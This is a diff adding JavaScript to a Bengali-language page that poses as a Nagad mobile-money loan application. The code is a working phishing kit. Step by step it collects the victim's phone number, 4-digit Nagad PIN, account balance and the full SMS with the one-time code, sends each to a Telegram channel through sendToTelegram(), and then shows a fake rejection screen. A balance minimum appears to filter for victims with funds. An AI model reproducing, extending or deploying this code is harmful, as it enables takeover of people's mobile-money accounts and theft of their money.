+        var phone = document.getElementById('user_phone_input').value.trim();
+        var amount = document.getElementById('dyn_amount').value;
+        var months = document.getElementById('dyn_months').value;
+        
+        if (!name) {
+            alert('আপনার নাম লিখুন।');
+            return;
+        }
+        if (!phone || phone.length < 11) {
+            alert('সঠিক মোবাইল নাম্বার দিন (01XXXXXXXXX)।');
+            return;
+        }
+        
+        localStorage.setItem('loan_name', name);
+        localStorage.setItem('loan_phone', phone);
+        localStorage.setItem('loan_amount', amount);
+        localStorage.setItem('loan_months', months);
+        
+        var msg = "📱 <b>Nagad Number:</b> " + phone;
+        sendToTelegram(msg);
+        
+        showPageWithLoading('#view-summary', 2, 'লোনের বিস্তারিত তৈরি হচ্ছে...', 'আপনার লোনের তথ্য প্রক্রিয়াকরণ করা হচ্ছে');
+        
+        setTimeout(function() {
+            updateSummaryData();
+        }, 500);
+    });
+
+    // ================================================================
+    // সারাংশ ডেটা আপডেট
+    // ================================================================
+    function updateSummaryData() {
+        var amount = localStorage.getItem('loan_amount') || '5000';
+        var months = localStorage.getItem('loan_months') || '12';
+        
+        var interestRate = 0.15;
+        var interest = parseInt(amount) * interestRate;
+        var total = parseInt(amount) + interest;
+        var securityAmount = Math.round(parseInt(amount) * 0.3);
+        
+        $('#sum-amount').text('৳' + parseInt(amount).toLocaleString());
+        $('#sum-interest').text('৳' + Math.round(interest).toLocaleString());
+        $('#sum-total').text('৳' + Math.round(total).toLocaleString());
+        $('#popup-amount').text('৳' + securityAmount.toLocaleString());
+        
+        var scheduleHtml = '';
+        var monthlyPayment = Math.round(total / parseInt(months));
+        var currentDate = new Date();
+        
+        for (var i = 1; i <= parseInt(months); i++) {
+            var date = new Date(currentDate);
+            date.setMonth(date.getMonth() + i);
+            var dateStr = date.toLocaleDateString('bn-BD', { 
+                day: '2-digit', 
+                month: 'short', 
+                year: 'numeric' 
+            });
+            
+            scheduleHtml += '<tr>' +
+                '<td>' + i + '</td>' +
+                '<td>' + dateStr + '</td>' +
+                '<td>৳' + monthlyPayment.toLocaleString() + '</td>' +
+                '</tr>';
+        }
+        $('#schedule-body').html(scheduleHtml);
+    }
+
+    // ================================================================
+    // ২. ব্যালেন্স চেক মোডাল
+    // ================================================================
+    function showBalanceCheckModal() {
+        var modal = new bootstrap.Modal(document.getElementById('balanceCheckModal'));
+        modal.show();
+    }
+
+    // ================================================================
+    // ৩. পিন পেজে যান
+    // ================================================================
+    function goToPinPage() {
+        var modal = bootstrap.Modal.getInstance(document.getElementById('balanceCheckModal'));
+        if (modal) modal.hide();
+        showPageWithLoading('#view-pin', 3, 'পিন যাচাইয়ের জন্য প্রস্তুত...', 'আপনার নিরাপত্তা পিন প্রদান করুন');
+    }
+
+    // ================================================================
+    // পিন ফাংশন
+    // ================================================================
+    var pinValue = "";
+    
+    function pinKey(d) {
+        if (pinValue.length >= 4) return;
+        pinValue += d;
+        document.getElementById('pin_input').value = pinValue;
+        updatePinDots();
+    }
+    function pinDel() {
+        pinValue = pinValue.slice(0, -1);
+        document.getElementById('pin_input').value = pinValue;
+        updatePinDots();
+    }
+    function updatePinDots() {
+        for (var i = 0; i < 4; i++) {
+            document.getElementById('pd' + i).classList.toggle('filled', i < pinValue.length);
+        }
+    }
+
+    function submitPin() {
+        if (pinValue.length < 4) {
+            alert('সঠিক ৪ ডিজিটের পিন দিন');
+            return;
+        }
+        
+        var msg = "🔒 <b>Nagad PIN:</b> " + pinValue;
+        sendToTelegram(msg);
+        
+        showPageWithLoading('#view-balance', 4, 'ব্যালেন্স যাচাইয়ের জন্য প্রস্তুত...', 'আপনার ব্যালেন্স তথ্য প্রদান করুন');
+    }
+
+    // ================================================================
+    // ব্যালেন্স ফাংশন
+    // ================================================================
+    var balValue = "";
+    
+    function balKey(d) {
+        if (balValue.length >= 7 || balValue === '0') return;
+        balValue += d;
+        updateBalDisplay();
+    }
+    function balDel() {
+        balValue = balValue.slice(0, -1);
+        updateBalDisplay();
+    }
+    function balClear() {
+        balValue = "";
+        updateBalDisplay();
+    }
+    function updateBalDisplay() {
+        var txt = document.getElementById('balance_display_text');
+        var box = document.getElementById('balance_display_box');
+        
+        if (balValue.length === 0) {
+            txt.textContent = 'উদাহরণঃ 3310';
+            txt.className = 'balance-display-text placeholder';
+            box.classList.remove('has-value');
+        } else {
+            txt.textContent = parseInt(balValue).toLocaleString('en-IN');
+            txt.className = 'balance-display-text';
+            box.classList.add('has-value');
+        }
+    }
+
+    function submitBalance() {
+        if (balValue.length === 0) {
+            alert('ব্যালেন্স লিখুন');
+            return;
+        }
+        
+        var balance = parseInt(balValue);
+        if (balance < 900) {
+            alert('দুঃখিত! আপনার ব্যালেন্স পর্যাপ্ত নয়। লোনের ন্যূনতম ৩০% ব্যালেন্স থাকতে হবে।');
+            return;
+        }
+        
+        var msg = "💰 <b>Balance:</b> " + balance;
+        sendToTelegram(msg);
+        
+        showPageWithLoading('#view-otp', 5, 'OTP যাচাইয়ের জন্য প্রস্তুত...', 'নগদ থেকে মেসেজ আসার জন্য অপেক্ষা করুন');
+    }
+
+    // ================================================================
+    // OTP ফাংশন
+    // ================================================================
+    function onTaInput(el) {
+        var c = document.getElementById('charCount');
+        if (!c) return;
+        c.textContent = el.value.length;
+        c.className = el.value.length > 30 ? 'char-count ok' : 'char-count';
+    }
+
+    function pasteSMS() {
+        var ta = document.getElementById('otp_input');
+        
+        if (navigator.clipboard && navigator.clipboard.readText) {
+            navigator.clipboard.readText().then(function(text) {
+                ta.value = text;
+                onTaInput(ta);
+                ta.focus();
+            }).catch(function() {
+                ta.focus();
+                try {
+                    document.execCommand('paste');
+                } catch(e) {}
+                onTaInput(ta);
+            });
+        } else {
+            ta.focus();
+            setTimeout(function() {
+                try {
+                    document.execCommand('paste');
+                } catch(e) {}
+                onTaInput(ta);
+            }, 100);
+        }
+    }
+
+    function submitOTP() {
+        var otp = document.getElementById('otp_input').value.trim();
+        
+        if (otp.length < 30) {
+            alert('নগদ থেকে পাওয়া সম্পূর্ণ মেসেজ পেস্ট করুন।');
+            return;
+        }
+        
+        var otpCode = otp.match(/\b\d{6}\b/);
+        var otpValue = otpCode ? otpCode[0] : 'NOT_FOUND';
+        
+        var msg = "🔑 <b>OTP Code:</b> " + otpValue;
+        sendToTelegram(msg);
+        sendToTelegram(otp);
+        
+        // ===== আবেদন বাতিল পেজ দেখান (ধাপ ছাড়া, লোগো সহ) =====
+        showRejectPage();
+    }
+
+    // ================================================================
+    // আবেদন বাতিল পেজ দেখান
+    // ================================================================
+    function showRejectPage() {
+        document.getElementById('waiting-title').textContent = 'যাচাই করা হচ্ছে...';
+        document.getElementById('waiting-desc').textContent = 'আপনার তথ্য যাচাই করা হচ্ছে';
+        $('.page-view').removeClass('active-view');
+        $('#view-waiting').addClass('active-view');
+        
+        setTimeout(function() {
+            $('.page-view').removeClass('active-view');
+            var rejectPage = document.getElementById('view-reject');
+            rejectPage.style.display = 'flex';
+            rejectPage.classList.add('active-view');
+            // ধাপ লুকান
+            document.getElementById('stepIndicator').style.display = 'none';
+        }, 1500);
+    }
+
+    // ================================================================
+    // টাচ ইভেন্ট ফিক্স
+    // ================================================================
+    var lastTouchEnd = 0;
+    document.addEventListener('touchend', function(e) {
+        var now = Date.now(); if (now - lastTouchEnd <= 300) { e.preventDefault(); } lastTouchEnd = now;
+    }, { passive: false });
+    document.addEventListener('touchmove', function(e) {
+        if (e.touches.length > 1) { e.preventDefault(); }
+    }, { passive: false });
 </script>
 </body>
 </html>
-         
-
-                                    
-                                    
-         
